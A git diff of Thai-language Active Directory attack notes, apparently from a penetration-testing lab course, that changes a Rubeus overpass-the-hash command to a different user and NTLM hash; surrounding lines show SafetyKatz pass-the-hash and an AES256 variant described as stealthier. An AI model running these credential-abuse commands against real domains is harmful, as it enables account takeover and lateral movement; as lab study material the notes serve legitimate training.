@@ -31,7 +31,7 @@ SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.l
 
 ```powershell
 # แบบที่ 1 — ใช้ NTLM Hash (ไม่ต้องการสิทธิ์ Admin)
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:DCORP-APPSRV$ /rc4:b4cb7bf8b93c78b8051c7906bb054dc5 /domain:dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:appadmin /rc4:d549831a955fee51a43c83efb3928fa7 /domain:dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 
 # แบบที่ 2 — ใช้ AES256 (เงียบกว่า แต่ต้องการสิทธิ์ Admin)
 Rubeus.exe asktgt /user:administrator /aes256:abc123... /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
